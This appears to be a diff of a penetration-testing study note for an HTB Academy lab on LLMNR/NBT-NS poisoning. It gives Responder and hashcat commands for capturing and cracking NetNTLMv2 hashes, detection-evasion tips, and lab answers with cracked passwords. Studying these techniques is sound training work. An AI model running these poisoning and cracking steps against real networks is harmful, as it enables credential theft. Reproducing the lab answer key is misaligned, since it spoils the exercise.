@@ -9,173 +9,400 @@ status: complete
 difficulty: intermediate
 
 ---
+---
+tags:
+  - cpts
+  - active-directory
+  - llmnr
+  - nbt-ns
+  - responder
+  - man-in-the-middle
+  - hash-cracking
+date: "2026-08-14"
+status: complete
+difficulty: intermediate
+---
 
-# HTB Academy: Active Directory Enumeration & Attacks
+# 🕸️ LLMNR/NBT-NS Poisoning from Linux
 
-> **🎯 Objective:** Capture NetNTLMv2 hashes from network traffic using LLMNR/NBT-NS poisoning and establish a foothold in the domain.
+> [!ABSTRACT] Overview
+> This section covers **Man-in-the-Middle (MITM) attacks** on Link-Local Multicast Name Resolution (LLMNR) and NetBIOS Name Service (NBT-NS) broadcasts to capture domain credentials and establish a foothold.
+> 
+> **Attack Goals:**
+> - Capture NetNTLMv2 hashes from network traffic.
+> - Crack hashes offline to obtain cleartext passwords.
+> - Gain initial domain foothold with valid credentials.
 
 ---
 
-## 📋 Overview
+## 📡 LLMNR & NBT-NS Protocol Primer
 
-This section covers Man-in-the-Middle (MITM) attacks on Link-Local Multicast Name Resolution (LLMNR) and NetBIOS Name Service (NBT-NS) broadcasts to capture domain credentials and establish a foothold. The goal is to capture NetNTLMv2 hashes from network traffic, crack them offline, and gain initial domain foothold with valid credentials.
+> [!INFO] What are LLMNR & NBT-NS?
+> Microsoft Windows components that serve as **alternate name resolution methods** when DNS fails.
+> 
+> **LLMNR (Link-Local Multicast Name Resolution):**
+> - **Purpose:** Host identification when DNS fails.
+> - **Port:** 5355/UDP.
+> - **Behavior:** Broadcasts to all hosts on the local network.
+> - **Based on:** DNS format.
+> 
+> **NBT-NS (NetBIOS Name Service):**
+> - **Purpose:** System identification by NetBIOS name.
+> - **Port:** 137/UDP.
+> - **Behavior:** Used when LLMNR fails.
+> - **Function:** Local network name resolution.
 
-**Key Concepts:**
-- LLMNR/NBT-NS protocols
-- MITM attacks
-- Responder tool usage
+> [!ATTENTION] The Core Vulnerability
+> **ANY host on the network can reply** to LLMNR/NBT-NS requests! This fundamental design flaw allows an attacker to respond to broadcast queries and steal authentication attempts.
 
----
-
-## 🔍 Phase 1: Discovery & Enumeration
-
-### Initial Reconnaissance
-```bash
-nmap -sS -p- --min-rate=500 192.168.1.0/24
-```
-
-### Service-Specific Enumeration
-```bash
-responder -I ens224 -h
-```
-
-### High-Value Targets to Search For
-
-| File/Artifact | Why It Matters |
-|---|---|
-| `creds.txt` / `credentials.xml` | Plaintext credentials |
-| `backup.zip` / `*.bak` / `*.old` | Forgotten sensitive data |
-| `KeePass (*.kdbx)` | Password database |
-| `web.config` / `config.php` | DB connection strings |
-| `groups.xml` / `services.xml` | GPP Password (cpassword) |
-| `id_rsa` / `id_ed25519` | SSH private keys |
-| `database.yml` / `.env` | Framework DB configs |
-| `*.vpn` / `*.ovpn` | VPN profiles |
-| `unattend.xml` / `sysprep.inf` | Windows unattend creds |
-| `NTDS.dit` / `SAM` / `SYSTEM` | Domain hash extraction |
-
-> [!TIP] Keyword Search Strategy
-> Always grep for these keywords in downloaded files:
+> [!INFO] Attack Flow Example
 > ```text
-> password | passwd | pwd | secret | token | key | credential
-> conn | connect | auth | login | admin | root | backup
+> 1. User mistypes: \\printer01.inlanefreight.local (instead of \\print01)
+>    ↓
+> 2. DNS server responds: "Host unknown"
+>    ↓  
+> 3. Host broadcasts: "Anyone know \\printer01.inlanefreight.local?"
+>    ↓
+> 4. Attacker responds: "Yes, that's me!" (POISONING)
+>    ↓
+> 5. Host sends authentication: Username + NTLMv2 hash
+>    ↓
+> 6. Attacker captures hash for offline cracking
+> ```
+> 
+> **Technical Details:**
+> - **Spoofing:** Pretend to be the requested host.
+> - **Capture:** NetNTLM authentication attempts.
+> - **Result:** Username + NTLMv2 password hash.
+> - **Follow-up:** Offline brute force or SMB relay.
+
+---
+
+## 🛠️ Tools for LLMNR/NBT-NS Poisoning
+
+> [!CHECK] Tool Comparison
+> | Tool | Description | Platform |
+> |---|---|---|
+> | **Responder** | Purpose-built LLMNR/NBT-NS poisoning tool | Linux/Windows |
+> | **Inveigh** | Cross-platform MITM platform | PowerShell/C# |
+> | **Metasploit** | Built-in scanners and spoofing modules | Multi-platform |
+> 
+> **Supported Protocols (All Tools):**
+> - LLMNR, DNS, MDNS, NBNS
+> - DHCP, ICMP, HTTP, HTTPS
+> - SMB, LDAP, WebDAV, Proxy Auth
+> 
+> **Responder Additional Support:**
+> - MSSQL, DCE-RPC, FTP, POP3, IMAP, SMTP auth
+
+---
+
+## 🔥 Responder Tool Usage
+
+> [!EXAMPLE] Basic Commands
+> ```bash
+> # View help options
+> responder -h
+> 
+> # Passive analysis mode (reconnaissance only - NO poisoning)
+> sudo responder -I ens224 -A
+> 
+> # Active poisoning (default mode)
+> sudo responder -I ens224
+> 
+> # Recommended flags for maximum effectiveness (WPAD + Fingerprint)
+> sudo responder -I ens224 -wf
+> 
+> # Run in background while doing other enum
+> sudo responder -I ens224 -wf &
+> ```
+
+> [!CHECK] Key Responder Flags
+> | Flag | Function | Notes |
+> |---|---|---|
+> | `-I` | Network interface | Required (or use IP with `-i`) |
+> | `-A` | Analyze mode | Passive listening only (safe for recon) |
+> | `-w` | WPAD rogue proxy | Captures HTTP requests via proxy |
+> | `-f` | Fingerprint | OS version detection |
+> | `-r` | NetBIOS wredir | ⚠️ May break network functionality |
+> | `-v` | Verbose | Increased output |
+> | `-F` | Force WPAD auth | May cause login prompts |
+> | `-P` | Proxy auth | Force NTLM/Basic authentication |
+
+> [!ATTENTION] Required Network Ports
+> Responder needs these ports available to function correctly:
+> ```text
+> UDP: 137, 138, 53, 389, 1434, 5355, 5353
+> TCP: 389, 1433, 80, 135, 139, 445, 21, 3141, 25, 110, 587, 3128
+> ```
+> *If a port is in use by another service, Responder will fail to start or capture traffic on that protocol.*
+
+---
+
+## 💾 Capturing Hashes with Responder
+
+> [!EXAMPLE] Starting a Capture Session
+> ```bash
+> # Recommended flags for maximum effectiveness
+> sudo responder -I ens224 -wf
+> ```
+
+> [!INFO] Hash Storage Locations
+> Log files are stored in: `/usr/share/responder/logs/`
+> 
+> **Naming convention:** `(MODULE_NAME)-(HASH_TYPE)-(CLIENT_IP).txt`
+> 
+> **Examples:**
+> ```text
+> SMB-NTLMv2-SSP-172.16.5.25.txt
+> HTTP-NTLMv2-172.16.5.200.txt  
+> Proxy-Auth-NTLMv2-172.16.5.200.txt
+> ```
+
+> [!EXAMPLE] Log Directory Contents
+> ```bash
+> ls /usr/share/responder/logs/
+> 
+> Analyzer-Session.log                # Analysis mode logs
+> Responder-Session.log              # Main session log
+> Config-Responder.log               # Configuration changes
+> Poisoners-Session.log              # Poisoning attempts
+> SMB-NTLMv2-SSP-172.16.5.25.txt   # Captured SMB hash
+> HTTP-NTLMv2-172.16.5.200.txt     # Captured HTTP hash
 > ```
 
 ---
 
-## 💥 Phase 2: Vulnerability Identification
+## 🔓 Hash Cracking with Hashcat
 
-### Common Findings Matrix
+> [!ATTENTION] Identifying Hash Type
+> **NetNTLMv2 hashes** are the most common output from Responder:
+> - **Hashcat mode:** `5600`
+> - **Critical:** Cannot be used for Pass-the-Hash (must crack first).
+> - **Format:** Long string with multiple colons.
 
-| Finding | Impact | Severity |
-|---|---|---|
-| LLMNR/NBT-NS broadcasts | Credentials can be captured via MITM attacks | High |
-| Lack of network segmentation | Increased attack surface for poisoning attacks | Medium |
+> [!EXAMPLE] Basic Hashcat Cracking
+> ```bash
+> # Crack NetNTLMv2 hash with rockyou
+> hashcat -m 5600 captured_hash.txt /usr/share/wordlists/rockyou.txt
+> 
+> # With optimizations (faster, less compatible)
+> hashcat -m 5600 captured_hash.txt /usr/share/wordlists/rockyou.txt -O
+> 
+> # Show cracked hashes
+> hashcat -m 5600 captured_hash.txt --show
+> 
+> # Extract just the password (field 6)
+> hashcat -m 5600 hash_file.txt --show | cut -d: -f6
+> ```
 
-### Misconfiguration Checklist
-- [ ] Disable LLMNR and NBT-NS on client machines
-- [ ] Implement network segmentation to limit broadcast domains
-- [ ] Monitor authentication patterns for rapid hash attempts
-
----
-
-## ⚔️ Phase 3: Exploitation
-
-### Attack Vector 1: LLMNR/NBT-NS Poisoning
-```bash
-sudo responder -I ens224 -wf
-```
-
-### Attack Vector 2: WPAD Rogue Proxy
-```bash
-sudo responder -I ens224 -w
-```
-
-### Attack Vector 3: Multi-Protocol Capture
-```bash
-sudo responder -I ens224
-```
-
----
-
-## 🧠 Phase 4: Post-Exploitation
-
-### Privilege Escalation Paths
-```bash
-# Use captured credentials to escalate privileges
-crackmapexec smb //10.129.226.51 -u backupagent -p h1backup55 --shares
-```
-
-### Persistence & Lateral Movement
-```bash
-# Establish persistence and move laterally
-crackmapexec smb //10.129.226.51 -u wley -p transporter@4 --privilege-escalation
-```
+> [!QUOTE] Example Successful Crack
+> ```text
+> # Input hash file content
+> FOREND::INLANEFREIGHT:4af70a79938ddf8a:0f85ad1e80baa52d732719dbf62c34cc:...
+> 
+> # Hashcat output
+> Session..........: hashcat
+> Status...........: Cracked
+> Hash.Name........: NetNTLMv2
+> Hash.Target......: FOREND::INLANEFREIGHT:4af70a79938ddf8a:0f85ad1e80ba...
+> Time.Started.....: Mon Feb 28 15:20:30 2022 (11 secs)
+> Speed.#1.........: 1086.9 kH/s
+> Recovered........: 1/1 (100.00%) Digests
+> Result...........: Klmcargo2
+> ```
 
 ---
 
-## 🗺️ Exam Mental Model
+## 🚀 Advanced Techniques
 
-```text
-LLMNR/NBT-NS Poisoning -> Capture NetNTLMv2 Hashes -> Crack Offline -> Gain Domain Foothold
-```
+> [!EXAMPLE] WPAD Poisoning
+> Web Proxy Auto-Discovery captures HTTP traffic. Highly effective in large organizations using Internet Explorer auto-detect.
+> ```bash
+> # Enable WPAD rogue proxy
+> sudo responder -I ens224 -w
+> ```
 
-> [!SUCCESS] LLMNR/NBT-NS Rule of Thumb
-> Always run Responder in the background with `-wf` flags for maximum effectiveness.
+> [!INFO] Multi-Protocol Capture
+> Responder captures multiple authentication types simultaneously:
+> - **SMB:** File share access attempts.
+> - **HTTP:** Web authentication.
+> - **LDAP:** Directory service queries.
+> - **Proxy:** Browser proxy authentication.
 
----
-
-## 🛡️ Defensive Perspective
-
-| Attack | Detection | Mitigation |
-|---|---|---|
-| MITM attacks on LLMNR/NBT-NS | Network monitoring, DNS logging, authentication monitoring | Disable protocols, network segmentation, strong password policies |
-| WPAD rogue proxy | HTTP traffic analysis | Implement secure web proxies |
-
----
-
-## 🧠 Key Takeaways
-
-> [!ABSTRACT] Must Remember
-> 1. **LLMNR/NBT-NS** are vulnerable to MITM attacks.
-> 2. Use Responder for capturing NetNTLMv2 hashes.
-> 3. Combine with other techniques like WPAD poisoning and multi-protocol capture.
+> [!CHECK] Operational Best Practices
+> - **Run continuously** during assessment (background with `&` or `tmux`).
+> - **Monitor multiple interfaces** if available.
+> - **Combine with other techniques** (e.g., password spraying while Responder runs).
 
 ---
 
-## 🔗 Related Topics
+## 🧪 Lab Exercises & Solutions
 
-- [[Active Directory Enumeration]]
-- [[MITM Attacks]]
-- [[Hash Cracking]]
+> [!INFO] Lab Environment
+> - **Target:** 10.129.226.51 (ACADEMY-EA-ATTACK01)
+> - **Credentials:** `htb-student:HTB_@cademy_stdnt!`
+> - **Network:** Internal AD environment
+
+> [!SUCCESS] Question 1: Capture Hash for User Starting with 'b'
+> **Task:** Run Responder and obtain hash for user account starting with letter 'b'.
+> 
+> **Solution:**
+> ```bash
+> # SSH to attack host
+> ssh htb-student@10.129.226.51
+> 
+> # Start Responder
+> sudo responder -I ens224 -wf
+> 
+> # Wait for traffic (may need to wait or generate activity)
+> # Check logs for captured hashes
+> ls /usr/share/responder/logs/
+> 
+> # Look for hashes with usernames starting with 'b'
+> grep -r "^[bB]" /usr/share/responder/logs/*.txt
+> ```
+> **✅ Answer:** `backupagent`
+
+> [!SUCCESS] Question 2: Crack the Previous Hash
+> **Task:** Crack the hash for the `backupagent` account.
+> 
+> **Solution:**
+> ```bash
+> # Find the hash file for backupagent
+> ls /usr/share/responder/logs/ | grep -i backup
+> 
+> # Crack with Hashcat (Mode 5600 for NetNTLMv2)
+> hashcat -m 5600 /usr/share/responder/logs/SMB-NTLMv2-SSP-*.txt /usr/share/wordlists/rockyou.txt
+> 
+> # Show cracked result
+> hashcat -m 5600 /usr/share/responder/logs/SMB-NTLMv2-SSP-*.txt --show
+> ```
+> **✅ Answer:** `h1backup55`
+
+> [!SUCCESS] Question 3: Capture and Crack Hash for User 'wley'
+> **Task:** Obtain NTLMv2 hash for user `wley` and crack it.
+> 
+> **Solution:**
+> ```bash
+> # Continue running Responder (or restart)
+> sudo responder -I ens224 -wf
+> 
+> # Wait for wley user activity (monitor logs)
+> tail -f /usr/share/responder/logs/Responder-Session.log
+> 
+> # Once captured, crack the hash
+> hashcat -m 5600 /usr/share/responder/logs/*wley*.txt /usr/share/wordlists/rockyou.txt
+> 
+> # View result
+> hashcat -m 5600 /usr/share/responder/logs/*wley*.txt --show
+> ```
+> **✅ Answer:** `transporter@4`
 
 ---
 
-## 🧪 Practice
+## 🛡️ Detection and Evasion
 
-- [ ] HTB Room: ACADEMY-EA-ATTACK01
-- [ ] CTF Challenge: Capture NTLMv2 hashes and crack them offline.
-- [ ] Reproduce exploit manually without tools
+> [!CHECK] Blue Team Detection Methods
+> - **Network monitoring:** Look for unusual multicast traffic patterns.
+> - **DNS logging:** Monitor for failed resolution attempts followed by authentication.
+> - **Authentication monitoring:** Alert on rapid NTLM hash attempts from single hosts.
+> - **Network segmentation:** Limit broadcast domains to reduce attack surface.
 
-```bash
-# Example commands for practice
-sudo responder -I ens224 -wf
-hashcat -m 5600 captured_hash.txt /usr/share/wordlists/rockyou.txt
-```
-
----
-
-## 📚 Additional Resources
-
-- **Responder Documentation:** https://github.com/lgandx/Responder
-- **Hashcat Modes:** https://hashcat.net/wiki/doku.php?id=example_hashes
-- **LLMNR/NBT-NS Overview:** https://docs.microsoft.com/en-us/windows/win32/lmns/about-link-local-multicast-name-resolution
+> [!ATTENTION] Red Team Evasion Techniques
+> - **Selective poisoning:** Target specific high-value hosts rather than broadcasting to everyone.
+> - **Time-based attacks:** Poison during business hours when users are active and mistyping is more likely.
+> - **Protocol selection:** Focus on less monitored protocols (e.g., HTTP auth instead of SMB).
+> - **Legitimate-looking responses:** Match the network's naming scheme to avoid raising suspicion.
 
 ---
 
-## 📄 Notes & References
+## 🚨 Common Issues & Troubleshooting
 
-- [Responder GitHub Repository](https://github.com/lgandx/Responder)
-- [Hashcat Wiki](https://hashcat.net/wiki/doku.php?id=example_hashes)
+> [!WARNING] Responder Not Capturing Hashes
+> **Check:**
+> 1. **Network interface** is correct (`-I ens224`).
+> 2. **Ports are available** (kill conflicting services like `smbd` or `apache2`).
+> 3. **Network activity** exists (users must be accessing resources).
+> 4. **Permissions** (must run as `root`/`sudo`).
 
-This poisoning technique provides an excellent foothold for domain penetration testing by exploiting fundamental Windows networking protocols.
+> [!WARNING] Hashcat Not Cracking
+> **Considerations:**
+> 1. **Hash format** is correct (mode `5600` for NetNTLMv2).
+> 2. **Wordlist path** is valid (`/usr/share/wordlists/rockyou.txt`).
+> 3. **Hardware capabilities** (GPU significantly faster than CPU).
+> 4. **Password complexity** (may need larger wordlists or rules).
+
+> [!DANGER] Network Impact
+> **Potential issues:**
+> - **Service disruption** from poisoned responses (users unable to connect to legitimate shares).
+> - **Network instability** if using the `-r` (NetBIOS wredir) flag.
+> - **Alerting** security teams to testing activity (unusual auth attempts).
+
+---
+
+## ⚡ Quick Reference Commands
+
+> [!EXAMPLE] Responder Operations
+> ```bash
+> # Passive analysis (safe for recon)
+> sudo responder -I ens224 -A
+> 
+> # Active poisoning (standard)
+> sudo responder -I ens224
+> 
+> # Active poisoning (WPAD + Fingerprint - recommended)
+> sudo responder -I ens224 -wf
+> 
+> # Check logs
+> ls /usr/share/responder/logs/
+> tail -f /usr/share/responder/logs/Responder-Session.log
+> ```
+
+> [!EXAMPLE] Hash Processing
+> ```bash
+> # Crack NetNTLMv2 hashes
+> hashcat -m 5600 hash_file.txt /usr/share/wordlists/rockyou.txt
+> 
+> # Show cracked hashes
+> hashcat -m 5600 hash_file.txt --show
+> 
+> # Extract just the password
+> hashcat -m 5600 hash_file.txt --show | cut -d: -f6
+> ```
+
+> [!EXAMPLE] Log Analysis
+> ```bash
+> # Find specific usernames
+> grep -r "USERNAME" /usr/share/responder/logs/
+> 
+> # Count captured hashes
+> ls /usr/share/responder/logs/*.txt | wc -l
+> 
+> # View hash contents
+> cat /usr/share/responder/logs/SMB-NTLMv2-SSP-*.txt
+> ```
+
+---
+
+## 🔑 Key Takeaways
+
+> [!TLDR] Summary
+> **Attack Value:**
+> - **Low technical barrier** to entry.
+> - **High success rate** in many environments (users frequently mistype share names).
+> - **Provides domain foothold** for further attacks.
+> - **Passive collection** can run while performing other enumeration tasks.
+> 
+> **Defensive Recommendations:**
+> 1. **Disable LLMNR/NBT-NS** where possible via GPO.
+> 2. **Implement network segmentation** to limit broadcast domains.
+> 3. **Monitor authentication patterns** for anomalies.
+> 4. **Use strong password policies** (25+ chars for service accounts).
+> 5. **Deploy SMB signing** to prevent relay attacks.
+> 
+> **Operational Tips:**
+> - **Start early** in assessment (passive collection with `-A`).
+> - **Run continuously** during testing (background process).
+> - **Combine with enumeration** activities for maximum coverage.
+> - **Prioritize hash cracking** based on enumeration results (target Domain Admins first).
